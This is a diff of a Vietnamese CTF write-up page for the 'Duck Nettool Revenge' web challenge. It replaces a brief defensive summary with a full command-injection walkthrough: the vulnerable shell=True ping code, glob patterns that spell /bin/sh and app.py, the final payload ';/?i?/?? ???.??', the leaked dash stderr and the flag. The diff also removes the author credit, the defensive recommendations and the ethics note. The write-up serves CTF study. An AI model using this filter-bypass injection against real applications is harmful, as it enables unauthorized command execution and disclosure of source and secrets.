@@ -5,73 +5,113 @@
   <meta name="viewport" content="width=device-width,initial-scale=1">
   <meta name="theme-color" content="#090b0b">
   <title>Duck Nettool Revenge | Hoang Ngoc Lam</title>
-  <meta name="description" content="Command injection qua bộ lọc ký tự nghiêm ngặt, tận dụng wildcard để gọi binary và stderr làm kênh exfiltration.">
+  <meta name="description" content="Command injection dưới alphabet allowlist: glob gọi dash, ép parse Python source và dùng stderr để leak docstring chứa flag.">
   <link rel="stylesheet" href="../../../static/css/writeup.css">
 </head>
 <body>
   <div class="noise" aria-hidden="true"></div>
   <header class="article-header">
     <a class="brand" href="../../../">HL<span>//</span>SEC</a>
-    <a class="back-link" href="../../../#writeups">← Tất cả writeup</a>
+    <a class="back-link" href="../../../events/">← Danh mục cuộc thi</a>
   </header>
   <main>
     <section class="article-hero">
       <div class="article-kicker"><span>V1T CTF 2026</span><span>Web</span></div>
       <h1>Duck Nettool Revenge</h1>
-      <p class="article-summary">Command injection qua bộ lọc ký tự nghiêm ngặt, tận dụng wildcard để gọi binary và stderr làm kênh exfiltration.</p>
+      <p class="article-summary">Command injection dưới alphabet allowlist: glob gọi dash, ép parse Python source và dùng stderr để leak docstring chứa flag.</p>
       <div class="article-meta">
         <span>2026-06-28</span>
-        <span>7 phút</span>
         <span>Hard</span>
-        <span>Tài liệu nhóm</span>
       </div>
       <div class="skill-tags"><span>Command injection</span><span>Wildcard</span><span>Shell</span><span>Error exfiltration</span></div>
     </section>
-    <div class="source-note"><strong>Ghi nhận tác giả gốc:</strong> tungdlm99. Đây là tài liệu nhóm được biên tập lại bằng tiếng Việt; hồ sơ không nhận quyền tác giả thay cho nguồn gốc.</div>
     <div class="article-layout">
-      <article class="writeup-body"><blockquote>
-<p><strong>Ghi nhận nguồn:</strong> bài gốc trong kho tư liệu mang tác giả <code>tungdlm99</code>. Bản tiếng Việt này là phần biên tập tóm lược cho kho kiến thức của đội.</p>
-</blockquote>
-<h2 id="pham-vi-va-muc-tieu">Phạm vi và mục tiêu</h2>
-<p>Ứng dụng cho phép chạy một công cụ mạng nhưng ghép input vào shell command. Bộ lọc chỉ cho phép một tập ký tự rất nhỏ, tạo cảm giác command injection không thể khai thác.</p>
-<h2 id="tom-tat-chuoi-khai-thac">Tóm tắt chuỗi khai thác</h2>
-<pre><code class="language-text">Input đi vào shell
-  → dùng ? để glob tên binary
-  → gọi dash mà không cần viết đầy đủ tên lệnh
-  → ép shell đọc nội dung app.py như cú pháp
-  → stderr phản hồi từng đoạn dữ liệu
-  → khôi phục secret/flag
+      <article class="writeup-body"><h2 id="tom-tat-exploit-chain">Tóm tắt exploit chain</h2>
+<pre><code class="language-text">target được ghép vào shell=True
+  -&gt; dấu ; vẫn được phép
+  -&gt; ? glob viết được /bin/sh và app.py
+  -&gt; dash parse Python source như shell script
+  -&gt; stderr được gộp vào HTTP response
+  -&gt; docstring của app.py làm lộ flag
 </code></pre>
-<h2 id="phan-tich-ky-thuat">Phân tích kỹ thuật</h2>
-<p>Điểm mấu chốt là bộ lọc ký tự không xóa bỏ ngữ nghĩa của shell. Wildcard <code>?</code> vẫn được shell mở rộng, vì vậy attacker có thể tham chiếu binary mà không cần gõ ký tự bị cấm.</p>
-<p>Khi output chuẩn bị giới hạn, thông báo lỗi trở thành kênh phụ. Đưa file Python vào <code>dash</code> tạo lỗi cú pháp chứa chính token từ source. Lặp có kiểm soát giúp khôi phục nội dung cần thiết dù không thể dùng <code>cat</code>, redirect hay dấu cách theo cách thông thường.</p>
-<h2 id="tac-dong">Tác động</h2>
-<ul>
-<li>Thực thi command ngoài ý định.</li>
-<li>Đọc source và secret qua error channel.</li>
-<li>Bypass blacklist ký tự.</li>
-</ul>
-<h2 id="khuyen-nghi-phong-thu">Khuyến nghị phòng thủ</h2>
-<ul>
-<li>Không truyền input người dùng qua shell; dùng API process với mảng argument.</li>
-<li>Allowlist giá trị nghiệp vụ, không allowlist ký tự.</li>
-<li>Không trả stderr chi tiết về client.</li>
-<li>Chạy process trong sandbox với filesystem tối thiểu.</li>
-</ul>
-<h2 id="bai-hoc">Bài học</h2>
-<p>Blacklist thường giới hạn cú pháp bề mặt nhưng bỏ sót semantics. Khi còn shell expansion, bề mặt tấn công vẫn rất lớn.</p>
+<h2 id="1-sink-va-rang-buoc-input">1. Sink và ràng buộc input</h2>
+<p>Ứng dụng dùng input <code>target</code> trong command ping:</p>
+<pre><code class="language-python">ALLOWED_TARGET_RE = re.compile(r&quot;^(?!.* \.)(?!.*\. )[i0-9.;?/ ]+$&quot;)
+command = f&quot;ping -c 1 {target}&quot;
+output = subprocess.check_output(
+    command,
+    shell=True,
+    stderr=STDOUT,
+    timeout=5,
+    text=True,
+    env={&quot;PATH&quot;: &quot;/bin:/usr/bin&quot;},
+)
+</code></pre>
+<p><code>shell=True</code> đã tạo command injection. Regex chỉ hạn chế cách viết command. Các ký tự còn dùng được là <code>i</code>, số, <code>.</code>, <code>;</code>, <code>?</code>, <code>/</code> và space.</p>
+<p>Hai lookahead chặn <code>" ."</code> và <code>". "</code>, nên không thể source file theo cú pháp <code>. app.py</code>. Tuy vậy <code>;</code> vẫn tách command và <code>?</code> vẫn là wildcard một ký tự của shell.</p>
+<h2 id="2-chon-file-can-leak">2. Chọn file cần leak</h2>
+<p>Đọc deployment trước khi payload giúp tránh đích sai:</p>
+<table>
+<thead>
+<tr>
+<th>File</th>
+<th>Trạng thái</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>flag.txt</code></td>
+<td>root-owned, mode <code>0000</code>, không đọc được bởi app user</td>
+</tr>
+<tr>
+<td><code>flag.py</code></td>
+<td>decoy chứa placeholder</td>
+</tr>
+<tr>
+<td><code>app.py</code></td>
+<td>app user đọc được; module docstring chứa câu có flag</td>
+</tr>
+</tbody></table>
+<p>Hạ tầng remote thay placeholder trong docstring bằng flag thật. Vì vậy mục tiêu là buộc process in source <code>app.py</code>, không phải đọc <code>flag.txt</code>.</p>
+<h2 id="3-dung-glob-de-goi-binary-va-filename">3. Dùng glob để gọi binary và filename</h2>
+<p>Trong filesystem challenge:</p>
+<pre><code class="language-text">/?i?/??   -&gt; /bin/sh
+???.??    -&gt; app.py
+</code></pre>
+<p>Pattern đầu cố định chữ <code>i</code> ở giữa <code>bin</code>, tránh glob mơ hồ như <code>/???/??</code>. Pattern thứ hai khớp duy nhất <code>app.py</code> tại working directory <code>/app</code>.</p>
+<h2 id="4-dung-dash-nhu-mot-error-oracle">4. Dùng dash như một error oracle</h2>
+<p>Khi <code>/bin/sh</code> (dash) nhận <code>app.py</code> làm script, nó cố parse Python như shell. Triple-quoted Python docstring không hợp lệ trong dash; dash đưa nội dung token lỗi vào stderr.</p>
+<p>Ứng dụng gộp <code>stderr=STDOUT</code>, do đó thông báo lỗi trở thành response HTML:</p>
+<pre><code class="language-text">app.py: 12:
+TODO / Deployment fixes
+...
+- The SHA-256 hash of v1t{...} is not realistically brute-forceable
+...
+: not found
+</code></pre>
+<p>Không cần <code>cat</code>, redirect hoặc pipe, tất cả đều không thể viết bằng alphabet còn lại.</p>
+<h2 id="5-payload-cuoi">5. Payload cuối</h2>
+<pre><code class="language-text">;/?i?/?? ???.??
+</code></pre>
+<p>Shell mở rộng và thực thi:</p>
+<pre><code class="language-text">ping -c 1 ; /bin/sh app.py
+</code></pre>
+<p>Payload chỉ dùng các ký tự được regex cho phép, đồng thời không chứa hai chuỗi bị lookahead chặn.</p>
+<h2 id="dau-vet-kiem-chung">Dấu vết kiểm chứng</h2>
+<p>Local container chỉ hiển thị <code>v1t{fake_flag}</code>, xác nhận chính xác primitive đọc docstring. Trên remote, cùng payload trả flag đã được thay vào hạ tầng:</p>
+<pre><code class="language-text">target=;/?i?/?? ???.??
+response -&gt; ... v1t{br0_th15_15_duck} ...
+</code></pre>
+<h2 id="flag">Flag</h2>
+<pre><code class="language-text">v1t{br0_th15_15_duck}
+</code></pre>
 </article>
       <nav class="article-toc" aria-label="Mục lục">
     <p class="toc-eyebrow">Mục lục bài viết</p>
     <ol>
-      <li class="toc-level-2"><a href="#pham-vi-va-muc-tieu">Phạm vi và mục tiêu</a></li><li class="toc-level-2"><a href="#tom-tat-chuoi-khai-thac">Tóm tắt chuỗi khai thác</a></li><li class="toc-level-2"><a href="#phan-tich-ky-thuat">Phân tích kỹ thuật</a></li><li class="toc-level-2"><a href="#tac-dong">Tác động</a></li><li class="toc-level-2"><a href="#khuyen-nghi-phong-thu">Khuyến nghị phòng thủ</a></li><li class="toc-level-2"><a href="#bai-hoc">Bài học</a></li>
+      <li class="toc-level-2"><a href="#tom-tat-exploit-chain">Tóm tắt exploit chain</a></li><li class="toc-level-2"><a href="#1-sink-va-rang-buoc-input">1. Sink và ràng buộc input</a></li><li class="toc-level-2"><a href="#2-chon-file-can-leak">2. Chọn file cần leak</a></li><li class="toc-level-2"><a href="#3-dung-glob-de-goi-binary-va-filename">3. Dùng glob để gọi binary và filename</a></li><li class="toc-level-2"><a href="#4-dung-dash-nhu-mot-error-oracle">4. Dùng dash như một error oracle</a></li><li class="toc-level-2"><a href="#5-payload-cuoi">5. Payload cuối</a></li><li class="toc-level-2"><a href="#dau-vet-kiem-chung">Dấu vết kiểm chứng</a></li><li class="toc-level-2"><a href="#flag">Flag</a></li>
     </ol>
   </nav>
     </div>
-    <aside class="scope-note">
-      <strong>Phạm vi đạo đức.</strong>
-      Nội dung mô tả kỹ thuật trong môi trường CTF/lab được cấp quyền. Không áp dụng lên hệ thống thực khi chưa có sự cho phép rõ ràng.
-    </aside>
   </main>
   <footer>
     <p>Hoang Ngoc Lam · Web Application Security · Offensive Security</p>
